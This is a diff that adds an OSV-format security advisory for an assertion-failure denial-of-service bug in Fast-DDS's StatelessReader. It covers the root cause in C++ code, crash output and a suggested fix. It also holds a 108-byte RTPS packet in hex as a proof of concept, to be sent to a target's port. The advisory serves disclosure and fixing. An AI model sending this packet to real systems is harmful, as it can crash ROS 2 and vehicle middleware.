@@ -1,0 +1,35 @@
+{
+  "schema_version": "1.6.0",
+  "id": "GHSA-g355-8h7f-6w8v",
+  "modified": "2026-11-30T09:19:14Z",
+  "published": "2026-11-30T09:19:14Z",
+  "summary": "# [Bug] SIGABRT: assertion failure in `StatelessReader::change_received` when receiving DATA from unmatched writer with EXCLUSIVE_OWNERSHIP_QOS",
+  "details": "# [Bug] SIGABRT: assertion failure in `StatelessReader::change_received` when receiving DATA from unmatched writer with EXCLUSIVE_OWNERSHIP_QOS\r\n\r\n**Repository:** https://github.com/eProsima/Fast-DDS  \r\n**Component:** `src/cpp/rtps/reader/StatelessReader.cpp`  \r\n**Version:** Fast-DDS v3.6.1  \r\n**Severity:** High — a single unauthenticated RTPS DATA message can crash any FastDDS participant whose DataReader uses EXCLUSIVE_OWNERSHIP_QOS  \r\n**CWE:** CWE-617: Reachable Assertion\r\n\r\n## Summary\r\n\r\nWhile testing FastDDS interoperability with crafted RTPS traffic, I found that a participant with a `StatelessReader` configured for `EXCLUSIVE_OWNERSHIP_QOS` will abort with a failed assertion when it receives a DATA submessage whose `writerEntityId` does not match any entry in its `matched_writers_` list. The crash is reproducible and requires no prior session state or authentication.\r\n\r\n## Root Cause\r\n\r\nIn `StatelessReader::change_received()`, there are two consecutive `if (EXCLUSIVE_OWNERSHIP_QOS)` blocks that operate on the same `writer` iterator, but the second one asserts the iterator is valid without verifying that the first block's lookup actually succeeded:\r\n\r\n```cpp\r\n// StatelessReader.cpp:338\r\nbool StatelessReader::change_received(CacheChange_t* change)\r\n{\r\n    if (!thereIsUpperRecordOf(change->writerGUID, change->sequenceNumber))\r\n    {\r\n        bool update_notified = true;\r\n\r\n        decltype(matched_writers_)::iterator writer = matched_writers_.end();\r\n        if ((dds::EXCLUSIVE_OWNERSHIP_QOS == m_att.ownershipKind) ||\r\n                (trusted_writer_entity_id_ == change->writerGUID.entityId))\r\n        {\r\n            // Search for the writer in matched_writers_\r\n            writer = std::find_if(matched_writers_.begin(), matched_writers_.end(),\r\n                            [change](const RemoteWriterInfo_t& item)\r\n                            {\r\n                                return item.guid == change->writerGUID;\r\n                            });\r\n            bool is_matched = matched_writers_.end() != writer;\r\n            update_notified = is_matched;   // false when writer is not found\r\n        }\r\n\r\n        // BUG: asserts writer != end() without checking is_matched first\r\n        if (dds::EXCLUSIVE_OWNERSHIP_QOS == m_att.ownershipKind)\r\n        {\r\n            assert(matched_writers_.end() != writer);  // line 363 — crashes here\r\n            change->reader_info.writer_ownership_strength = writer->ownership_strength;\r\n        }\r\n        ...\r\n    }\r\n}\r\n```\r\n\r\nWhen a DATA arrives from a writer GUID that is not in `matched_writers_` (for example, with a spoofed or zeroed `writerEntityId`), the search sets `writer = matched_writers_.end()` and `update_notified = false`. The subsequent assert at line 363 then fires unconditionally because ownership exclusivity is still true. `acceptMsgFrom()` can let the message through via the `accept_messages_from_unknown_writers_` path or the `trusted_writer_entity_id_` check, so the inconsistency between what is accepted and what the assert expects is reachable from the network.\r\n\r\n## Crash Output\r\n\r\n```\r\nFastddsFuzz: .../src/cpp/rtps/reader/StatelessReader.cpp:363:\r\nbool eprosima::fastdds::rtps::StatelessReader::change_received(\r\n    eprosima::fastdds::rtps::CacheChange_t*):\r\nAssertion `matched_writers_.end() != writer' failed.\r\n```\r\n\r\nExit code: 134 (SIGABRT). Two independent reader participants in the same domain aborted simultaneously.\r\n\r\n## Proof of Concept\r\n\r\nThe following 108-byte RTPS packet triggers the crash. It contains an `INFO_DST` submessage directing the packet to the target participant, an `INFO_TS` timestamp, a DATA submessage with `writerEntityId = 0x00000000` (ENTITYID_UNKNOWN), and a trailing HEARTBEAT. Send it to the target participant's RTPS unicast port.\r\n\r\n```\r\n52 54 50 53 02 03 01 0f 01 0f 0e fd e5 94 97 4e\r\n00 00 00 00 0e 01 0c 00 01 0f 0e fd 24 95 b5 11\r\n03 00 00 00 09 01 08 00 fc cb 1f 6a c8 01 c7 9d\r\n15 05 28 00 00 00 10 00 00 00 00 00 00 00 00 00\r\n00 00 00 00 26 00 00 00 00 01 00 02 00 00 00 00\r\n06 00 00 00 31 5f 32 5f 31 00 00 00 07 01 1c 00\r\n00 00 00 00 00 00 02 03 00 00 00 00 26 00 00 00\r\n00 00 00 00 26 00 00 00 2b 00 00 00\r\n```\r\n\r\nKey field in the DATA submessage (bytes at offset 0x2e–0x31):\r\n\r\n```\r\n00 00 00 00   # writerEntityId = ENTITYID_UNKNOWN (spoofed/zeroed)\r\n              # original value was 00 00 02 03\r\n```\r\n\r\nThe receiver has a DataReader with `EXCLUSIVE_OWNERSHIP_QOS`. On receiving this packet, it looks up the writer by GUID in `matched_writers_`, fails to find it, and hits the unchecked assert.\r\n\r\n## Affected Configuration\r\n\r\nThe crash is specific to `StatelessReader` instances with `ownershipKind = EXCLUSIVE_OWNERSHIP_QOS`. The reader does not need to be in any particular matching state; any reader configured with exclusive ownership is vulnerable from the moment it starts.\r\n\r\n## Impact\r\n\r\nCWE-617 (Reachable Assertion). Any host that can send UDP packets to a FastDDS participant's RTPS port can abort the process with a single message, requiring no prior communication or authentication. In systems where multiple participants share the same DDS domain and RTPS multicast group, a single packet can bring down all affected readers simultaneously. This is a straightforward denial-of-service vector for ROS 2 nodes, autonomous vehicle middleware, and any other application built on FastDDS with exclusive ownership QoS.\r\n\r\n## Suggested Fix\r\n\r\nBefore executing the assert, check whether the writer was actually found. If it was not, the change cannot be processed and the function should return early:\r\n\r\n```cpp\r\nif (dds::EXCLUSIVE_OWNERSHIP_QOS == m_att.ownershipKind)\r\n{\r\n    if (!update_notified)\r\n    {\r\n        // Writer is not in matched_writers_; discard the change safely.\r\n        return false;\r\n    }\r\n    assert(matched_writers_.end() != writer);  // now provably true\r\n    change->reader_info.writer_ownership_strength = writer->ownership_strength;\r\n}\r\n```\r\n\r\nAlternatively, a pre-check at the top of `change_received` can reject changes from unrecognized writers before any iterator is involved.\r\n",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "fastdds"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.14.7"
+            },
+            {
+              "last_affected": "3.6.2"
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "references": [
+    {
+      "type": "ADVISORY",
+      "url": "https://github.com/eProsima/Fast-DDS/security/advisories/GHSA-g355-8h7f-6w8v"
+    }
+  ]
+}
